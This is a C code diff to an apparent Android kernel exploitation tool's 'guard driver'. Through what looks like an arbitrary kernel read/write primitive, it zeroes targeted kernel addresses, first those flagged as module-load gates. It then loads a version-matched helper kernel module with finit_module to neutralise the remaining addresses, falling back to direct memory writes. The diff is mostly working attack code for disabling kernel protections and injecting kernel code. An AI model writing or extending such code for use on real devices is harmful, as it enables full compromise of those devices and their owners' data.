@@ -5,13 +5,21 @@
  * carried over the two existing pipes (st_fd child->parent, go_fd
  * parent->child).
  */
+#define _GNU_SOURCE
 #include "guard/guard_driver.h"
 
+#include <fcntl.h>
 #include <errno.h>
 #include <stdarg.h>
 #include <stdio.h>
 #include <string.h>
+#include <sys/syscall.h>
+#include <sys/utsname.h>
 #include <unistd.h>
+
+#ifndef __NR_finit_module
+#define __NR_finit_module 273
+#endif
 
 #define HD_MSG_MAGIC 0x48444e53u
 enum {
@@ -139,6 +147,111 @@ static int gd_wait_ack(int fd)
     return a.count == 0 ? 0 : -1;
 }
 
+static int gd_verify_targets(struct hd_ctx *ctx, const struct hd_targets *t,
+                             int *need, int round, int gates_only,
+                             const struct gd_log *log)
+{
+    int i, bad = 0;
+
+    for (i = 0; i < t->count; i++) {
+        uint64_t v = 0;
+        int r;
+
+        if (gates_only && !(t->v[i].flags & HD_TGT_LOAD_GATE))
+            continue;
+        r = hd_read64(ctx, t->v[i].addr, &v);
+        if (r != 0 || v != 0) {
+            need[i] = 1;
+            bad++;
+            gd_say(log,
+                   "[!] guard: verify round=%d FAIL [%d] %s @ %#llx "
+                   "rc=%d val=%#llx", round, i, t->v[i].what,
+                   (unsigned long long)t->v[i].addr, r,
+                   (unsigned long long)v);
+        } else {
+            need[i] = 0;
+            gd_say(log, "[+] guard: verify round=%d ok   [%d] %s @ %#llx",
+                   round, i, t->v[i].what,
+                   (unsigned long long)t->v[i].addr);
+        }
+    }
+    return bad;
+}
+
+static int gd_helper_path(const char *dir, char *out, size_t outlen)
+{
+    struct utsname u;
+    const char *p;
+    int major = 0, minor = 0, android = 0;
+
+    if (!dir || !dir[0] || uname(&u) != 0)
+        return -1;
+    p = u.release;
+    while (*p >= '0' && *p <= '9')
+        major = major * 10 + (*p++ - '0');
+    if (*p == '.')
+        p++;
+    while (*p >= '0' && *p <= '9')
+        minor = minor * 10 + (*p++ - '0');
+    p = strstr(u.release, "android");
+    if (p) {
+        p += 7;
+        while (*p >= '0' && *p <= '9')
+            android = android * 10 + (*p++ - '0');
+    }
+    if (!major || !android)
+        return -1;
+    snprintf(out, outlen, "%s/vgo-helper-android%d-%d.%d.ko", dir, android,
+             major, minor);
+    return access(out, R_OK) == 0 ? 0 : -1;
+}
+
+static int gd_load_helper(const char *path, const struct hd_targets *t,
+                          const int *need, const struct gd_log *log)
+{
+    char args[1024];
+    size_t off = 0;
+    int i, n = 0, fd;
+    long rc;
+    int e;
+
+    if (snprintf(args, sizeof args, "targets=") < 0)
+        return -1;
+    off = strlen("targets=");
+    for (i = 0; i < t->count; i++) {
+        int w;
+
+        if (!need[i] || (t->v[i].flags & HD_TGT_LOAD_GATE))
+            continue;
+        w = snprintf(args + off, sizeof args - off, "%s0x%llx", n ? "," : "",
+                     (unsigned long long)t->v[i].addr);
+        if (w < 0 || (size_t)w >= sizeof args - off) {
+            gd_say(log, "[!] guard: helper target list too long; falling back");
+            return -1;
+        }
+        off += (size_t)w;
+        n++;
+    }
+    if (!n)
+        return 0;
+    fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0) {
+        gd_say(log, "[!] guard: helper open %s failed errno=%d", path, errno);
+        return -1;
+    }
+    errno = 0;
+    rc = syscall(__NR_finit_module, fd, args, 0);
+    e = errno;
+    close(fd);
+    if (rc != 0) {
+        gd_say(log, "[!] guard: helper load %s rc=%ld errno=%d; falling back",
+               path, rc, e);
+        return -1;
+    }
+    gd_say(log, "[+] guard: helper loaded %s targets=%d", path, n);
+    return 0;
+}
+
 int guard_driver_child_run(int st_fd, int go_fd,
                            const struct guard_driver_child_config *cfg)
 {
@@ -237,47 +350,114 @@ int guard_driver_child_run(int st_fd, int go_fd,
         gd_say(&log, "[+] guard: target[%d] %s @ %#llx", i,
                targets.v[i].what, (unsigned long long)targets.v[i].addr);
 
-    for (i = 0; i < targets.count; i++)
-        need[i] = 1;
-    for (round = 0; round < 3; round++) {
-        int nneed = 0;
-        uint32_t kind = round ? HD_MSG_RETRY : HD_MSG_PLAN;
+    {
+        char helper_path[256] = "";
+        int helper_ready = 0;
+        int n_gate = 0, n_other = 0;
 
         for (i = 0; i < targets.count; i++)
-            if (need[i])
-                nneed++;
-        if (!nneed)
-            break;
-        if (gd_send_msg(st_fd, kind, &targets, need, nneed) != 0 ||
-            gd_wait_ack(go_fd) != 0) {
-            gd_say(&log, "[-] guard: handshake transport failed (round %d)",
-                   round);
-            goto out;
-        }
-        bad = 0;
-        for (i = 0; i < targets.count; i++) {
-            uint64_t v = 0;
-            int r = hd_read64(&ctx, targets.v[i].addr, &v);
-
-            if (r != 0 || v != 0) {
-                need[i] = 1;
-                bad++;
-                gd_say(&log,
-                       "[!] guard: verify round=%d FAIL [%d] %s @ %#llx "
-                       "rc=%d val=%#llx", round, i, targets.v[i].what,
-                       (unsigned long long)targets.v[i].addr, r,
-                       (unsigned long long)v);
-            } else {
-                need[i] = 0;
-                gd_say(&log, "[+] guard: verify round=%d ok   [%d] %s @ %#llx",
-                       round, i, targets.v[i].what,
-                       (unsigned long long)targets.v[i].addr);
+            need[i] = 1;
+        if (cfg->helper_dir && cfg->helper_dir[0] &&
+            gd_helper_path(cfg->helper_dir, helper_path,
+                           sizeof helper_path) == 0) {
+            for (i = 0; i < targets.count; i++) {
+                if (targets.v[i].flags & HD_TGT_LOAD_GATE)
+                    n_gate++;
+                else
+                    n_other++;
             }
+            helper_ready = n_other > 0;
         }
-        if (!bad) {
-            gd_say(&log, "[+] guard: neutralised %d/%d target(s) verified zero",
-                   targets.count, targets.count);
-            break;
+        if (helper_ready) {
+            gd_say(&log,
+                   "[+] guard: helper %s (load-gate=%d helper=%d)",
+                   helper_path, n_gate, n_other);
+            if (n_gate) {
+                int gate_need[HD_MAX_TARGETS];
+
+                for (round = 0; round < 3; round++) {
+                    int nneed = 0;
+
+                    for (i = 0; i < targets.count; i++) {
+                        gate_need[i] = (targets.v[i].flags & HD_TGT_LOAD_GATE)
+                                               ? need[i]
+                                               : 0;
+                        if (gate_need[i])
+                            nneed++;
+                    }
+                    if (!nneed) {
+                        bad = 0;
+                        break;
+                    }
+                    if (gd_send_msg(st_fd, round ? HD_MSG_RETRY : HD_MSG_PLAN,
+                                    &targets, gate_need, nneed) != 0 ||
+                        gd_wait_ack(go_fd) != 0) {
+                        gd_say(&log,
+                               "[-] guard: handshake transport failed "
+                               "(gate round %d)", round);
+                        goto out;
+                    }
+                    bad = gd_verify_targets(&ctx, &targets, need, round, 1,
+                                            &log);
+                    if (!bad)
+                        break;
+                }
+            } else {
+                bad = 0;
+            }
+            if (bad) {
+                gd_say(&log,
+                       "[!] guard: load gate incomplete; helper skipped, "
+                       "falling back to writes");
+            } else if (gd_load_helper(helper_path, &targets, need, &log) == 0) {
+                bad = gd_verify_targets(&ctx, &targets, need, 3, 0, &log);
+                if (!bad)
+                    gd_say(&log,
+                           "[+] guard: neutralised %d/%d target(s) verified "
+                           "zero", targets.count, targets.count);
+            } else {
+                gd_say(&log,
+                       "[!] guard: helper unavailable; falling back to writes");
+                bad = 1;
+            }
+        } else {
+            if (gd_send_msg(st_fd, HD_MSG_PLAN, &targets, need,
+                            targets.count) != 0 ||
+                gd_wait_ack(go_fd) != 0) {
+                gd_say(&log, "[-] guard: handshake transport failed (round 0)");
+                goto out;
+            }
+            bad = gd_verify_targets(&ctx, &targets, need, 0, 0, &log);
+            if (!bad)
+                gd_say(&log,
+                       "[+] guard: neutralised %d/%d target(s) verified zero",
+                       targets.count, targets.count);
+        }
+        if (bad) {
+            for (round = 1; round < 3; round++) {
+                int nneed = 0;
+
+                for (i = 0; i < targets.count; i++)
+                    if (need[i])
+                        nneed++;
+                if (!nneed)
+                    break;
+                if (gd_send_msg(st_fd, HD_MSG_RETRY, &targets, need,
+                                nneed) != 0 ||
+                    gd_wait_ack(go_fd) != 0) {
+                    gd_say(&log,
+                           "[-] guard: handshake transport failed (round %d)",
+                           round);
+                    goto out;
+                }
+                bad = gd_verify_targets(&ctx, &targets, need, round, 0, &log);
+                if (!bad) {
+                    gd_say(&log,
+                           "[+] guard: neutralised %d/%d target(s) verified "
+                           "zero", targets.count, targets.count);
+                    break;
+                }
+            }
         }
     }
     for (bad = 0, i = 0; i < targets.count; i++)
